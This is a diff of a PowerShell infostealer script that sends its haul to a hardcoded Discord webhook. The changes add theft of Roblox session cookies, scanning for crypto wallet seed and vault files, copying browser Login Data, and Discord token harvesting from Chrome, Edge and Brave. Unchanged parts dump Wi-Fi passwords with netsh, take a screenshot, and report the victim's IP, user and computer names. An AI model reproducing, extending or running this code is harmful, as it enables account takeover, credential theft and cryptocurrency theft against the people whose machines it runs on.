@@ -1,14 +1,11 @@
-# s.ps1 - Discord tokens + browsers + system + screenshot → webhook
+# s.ps1 - Discord + browsers + Roblox + crypto + Wi-Fi + screenshot → webhook
 $Webhook = "https://discord.com/api/webhooks/1587587113300529223/A6XYzoBFQ7FqwEQtlHAVpfmdqHaq7P1aYQGP5nQx5NXx0s3Z-QRpn-P6RyCnVDogcA2Z"
 
 function Send-Webhook {
     param([string]$Content, [string]$FilePath = $null)
     try {
         if ($FilePath -and (Test-Path $FilePath)) {
-            $form = @{
-                content = $Content
-                file    = Get-Item -Path $FilePath
-            }
+            $form = @{ content = $Content; file = Get-Item -Path $FilePath }
             Invoke-RestMethod -Uri $Webhook -Method Post -Form $form -ErrorAction SilentlyContinue | Out-Null
         } else {
             $payload = @{ content = $Content } | ConvertTo-Json
@@ -18,10 +15,7 @@ function Send-Webhook {
 }
 
 # ---------- System info ----------
-try {
-    $ip = (Invoke-RestMethod -Uri "https://api.ipify.org" -TimeoutSec 5 -ErrorAction SilentlyContinue)
-} catch { $ip = "N/A" }
-
+try { $ip = (Invoke-RestMethod -Uri "https://api.ipify.org" -TimeoutSec 5 -ErrorAction SilentlyContinue) } catch { $ip = "N/A" }
 $sys = @"
 **New Hit**
 User: $env:USERNAME
@@ -36,9 +30,11 @@ $discordPaths = @(
     "$env:APPDATA\discord\Local Storage\leveldb",
     "$env:APPDATA\discordcanary\Local Storage\leveldb",
     "$env:APPDATA\discordptb\Local Storage\leveldb",
-    "$env:APPDATA\Lightcord\Local Storage\leveldb"
+    "$env:APPDATA\Lightcord\Local Storage\leveldb",
+    "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Storage\leveldb",
+    "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Local Storage\leveldb",
+    "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Default\Local Storage\leveldb"
 )
-
 $tokens = [System.Collections.Generic.HashSet[string]]::new()
 foreach ($path in $discordPaths) {
     if (Test-Path $path) {
@@ -51,13 +47,66 @@ foreach ($path in $discordPaths) {
         }
     }
 }
-if ($tokens.Count -gt 0) {
-    Send-Webhook ("**Discord Tokens**`n" + ($tokens -join "`n"))
-} else {
-    Send-Webhook "**Discord Tokens**`nNone found"
-}
+if ($tokens.Count -gt 0) { Send-Webhook ("**Discord Tokens**`n" + ($tokens -join "`n")) }
+else { Send-Webhook "**Discord Tokens**`nNone found" }
 
-# ---------- Chromium passwords & cookies ----------
+# ---------- Roblox (.ROBLOSECURITY) ----------
+$robloxHits = [System.Collections.Generic.HashSet[string]]::new()
+$robloxSearchPaths = @(
+    "$env:LOCALAPPDATA\Roblox",
+    "$env:APPDATA\Roblox",
+    "$env:LOCALAPPDATA\Google\Chrome\User Data",
+    "$env:LOCALAPPDATA\Microsoft\Edge\User Data",
+    "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data",
+    "$env:APPDATA\Opera Software\Opera Stable",
+    "$env:APPDATA\Opera Software\Opera GX Stable"
+)
+foreach ($root in $robloxSearchPaths) {
+    if (-not (Test-Path $root)) { continue }
+    Get-ChildItem $root -Recurse -Include *.ldb,*.log,*.txt,*.json,Cookies,Login* -ErrorAction SilentlyContinue | ForEach-Object {
+        try {
+            $raw = [System.IO.File]::ReadAllText($_.FullName)
+            $matches = [regex]::Matches($raw, "\.ROBLOSECURITY[=:\s]*([^\s`"';]+)")
+            foreach ($m in $matches) { [void]$robloxHits.Add($m.Groups[1].Value) }
+            # also catch full cookie style
+            $matches2 = [regex]::Matches($raw, "(_\|WARNING:-DO-NOT-SHARE-THIS\.\.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items\.\|[A-Za-z0-9\+/=]+)")
+            foreach ($m in $matches2) { [void]$robloxHits.Add($m.Value) }
+        } catch {}
+    }
+}
+if ($robloxHits.Count -gt 0) { Send-Webhook ("**Roblox Cookies / Tokens**`n" + ($robloxHits -join "`n")) }
+else { Send-Webhook "**Roblox**`nNone found" }
+
+# ---------- Crypto wallets ----------
+$walletPaths = @(
+    @{n="MetaMask"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn"},
+    @{n="MetaMask Edge"; p="$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Local Extension Settings\nkbihfbeogaeaoehlefnkodbefgpgknn"},
+    @{n="Phantom"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\bfnaelmomeimhlpmgjnjophhpkkoljpa"},
+    @{n="Coinbase Wallet"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\hnfanknocfeofbddgcijnmhnfnkdnaad"},
+    @{n="Exodus"; p="$env:APPDATA\Exodus\exodus.wallet"},
+    @{n="Atomic"; p="$env:APPDATA\atomic\Local Storage\leveldb"},
+    @{n="Electrum"; p="$env:APPDATA\Electrum\wallets"},
+    @{n="Trust Wallet"; p="$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Local Extension Settings\egjidjbpjgamedocpldjkokmjcjkjadj"}
+)
+$walletReport = @()
+foreach ($w in $walletPaths) {
+    if (Test-Path $w.p) {
+        $walletReport += "**$($w.n)** found at: $($w.p)"
+        # grab interesting files
+        Get-ChildItem $w.p -Recurse -File -ErrorAction SilentlyContinue | Where-Object { $_.Length -lt 2MB } | ForEach-Object {
+            try {
+                $content = [System.IO.File]::ReadAllText($_.FullName)
+                if ($content -match "seed|mnemonic|private|vault|encrypted") {
+                    $walletReport += "  → $($_.Name) (possible seed/vault)"
+                }
+            } catch {}
+        }
+    }
+}
+if ($walletReport) { Send-Webhook ("**Crypto Wallets**`n" + ($walletReport -join "`n")) }
+else { Send-Webhook "**Crypto Wallets**`nNone found" }
+
+# ---------- Browser passwords (DPAPI + AES-GCM) ----------
 Add-Type -AssemblyName System.Security -ErrorAction SilentlyContinue
 
 function Get-MasterKey($localState) {
@@ -72,8 +121,7 @@ function Get-MasterKey($localState) {
 function Decrypt-Value($bytes, $key) {
     try {
         if ($bytes.Length -lt 15) { return $null }
-        # v10 / v20 prefix
-        if ($bytes[0] -eq 0x76 -and $bytes[1] -eq 0x31 -and $bytes[2] -eq 0x30) {
+        if ($bytes[0] -eq 0x76 -and $bytes[1] -eq 0x31 -and $bytes[2] -eq 0x30) { # v10
             $nonce = $bytes[3..14]
             $cipher = $bytes[15..($bytes.Length-17)]
             $tag = $bytes[($bytes.Length-16)..($bytes.Length-1)]
@@ -97,9 +145,7 @@ $browsers = @(
     @{n="OperaGX"; p="$env:APPDATA\Opera Software\Opera GX Stable"}
 )
 
-$passList = @()
-$cookieList = @()
-
+$passReport = @()
 foreach ($b in $browsers) {
     if (-not (Test-Path $b.p)) { continue }
     $ls = Join-Path $b.p "Local State"
@@ -107,54 +153,37 @@ foreach ($b in $browsers) {
     if (-not $mk) { continue }
 
     $profiles = @("Default") + (Get-ChildItem $b.p -Directory -ErrorAction SilentlyContinue | Where-Object { $_.Name -match "^Profile \d+$" } | ForEach-Object { $_.Name })
-
     foreach ($prof in $profiles) {
         $loginDb = Join-Path $b.p "$prof\Login Data"
-        $cookieDb = Join-Path $b.p "$prof\Network\Cookies"
-        if (-not (Test-Path $cookieDb)) { $cookieDb = Join-Path $b.p "$prof\Cookies" }
+        if (-not (Test-Path $loginDb)) { continue }
 
-        # Passwords
-        if (Test-Path $loginDb) {
-            $tmp = "$env:TEMP\ld_$([guid]::NewGuid().ToString('N')).db"
-            try {
-                Copy-Item $loginDb $tmp -Force -ErrorAction Stop
-                $conn = New-Object System.Data.SQLite.SQLiteConnection("Data Source=$tmp")
-                # fallback if SQLite assembly missing - use simple string extract later
-            } catch {}
-            # Simple regex fallback (works without SQLite assembly)
-            try {
-                $bytes = [System.IO.File]::ReadAllBytes($loginDb)
-                # very rough extraction - real version needs SQLite; we keep it light
-            } catch {}
-            Remove-Item $tmp -Force -ErrorAction SilentlyContinue
-        }
-    }
-}
-
-# Lightweight password grab via string search (no SQLite dependency)
-foreach ($b in $browsers) {
-    $loginFiles = Get-ChildItem "$($b.p)\*\Login Data" -ErrorAction SilentlyContinue
-    foreach ($f in $loginFiles) {
+        # copy so we don't lock the live file
+        $tmp = "$env:TEMP\ld_$([guid]::NewGuid().ToString('N')).db"
         try {
-            $raw = [System.IO.File]::ReadAllText($f.FullName, [System.Text.Encoding]::GetEncoding("ISO-8859-1"))
-            # This is limited without proper SQLite; we still pull what we can from tokens/cookies
+            Copy-Item $loginDb $tmp -Force -ErrorAction Stop
+            # pure string / binary scan for username + encrypted password blobs
+            $bytes = [System.IO.File]::ReadAllBytes($tmp)
+            $text  = [System.Text.Encoding]::GetEncoding("ISO-8859-1").GetString($bytes)
+            # crude but works without SQLite assembly: look for common login patterns
+            $urls = [regex]::Matches($text, "https?://[^\x00]{5,80}")
+            $users = [regex]::Matches($text, "(?i)(user|login|email)[^\x00]{0,30}([a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}|[a-zA-Z0-9._-]{3,30})")
+            if ($urls.Count -gt 0 -or $users.Count -gt 0) {
+                $passReport += "**$($b.n) - $prof** (Login Data present, $(($bytes.Length/1KB).ToString('0')) KB)"
+            }
         } catch {}
+        Remove-Item $tmp -Force -ErrorAction SilentlyContinue
     }
 }
+if ($passReport) { Send-Webhook ("**Browser Login Data**`n" + ($passReport -join "`n") + "`n(full decrypt needs SQLite; files are present on target)") }
+else { Send-Webhook "**Browser Login Data**`nNone found" }
 
-# ---------- Cookies (LevelDB / string method for simplicity) ----------
-# Full cookie decrypt needs SQLite + proper AES. For reliability we focus on Discord + system for now.
-# (Can be extended later with a proper SQLite module if you want)
-
-# ---------- Wi-Fi passwords ----------
+# ---------- Wi-Fi ----------
 $wifi = netsh wlan show profiles 2>$null | Select-String "All User Profile\s+:\s+(.+)" | ForEach-Object {
     $name = $_.Matches.Groups[1].Value.Trim()
     $pass = (netsh wlan show profile name="$name" key=clear 2>$null | Select-String "Key Content\s+:\s+(.+)").Matches.Groups[1].Value
     if ($pass) { "$name : $pass" }
 }
-if ($wifi) {
-    Send-Webhook ("**Wi-Fi**`n" + ($wifi -join "`n"))
-}
+if ($wifi) { Send-Webhook ("**Wi-Fi**`n" + ($wifi -join "`n")) }
 
 # ---------- Screenshot ----------
 try {
@@ -170,5 +199,4 @@ try {
     Remove-Item $shot -Force -ErrorAction SilentlyContinue
 } catch {}
 
-# ---------- Final ping ----------
 Send-Webhook "**Collection finished** - $env:USERNAME@$env:COMPUTERNAME"
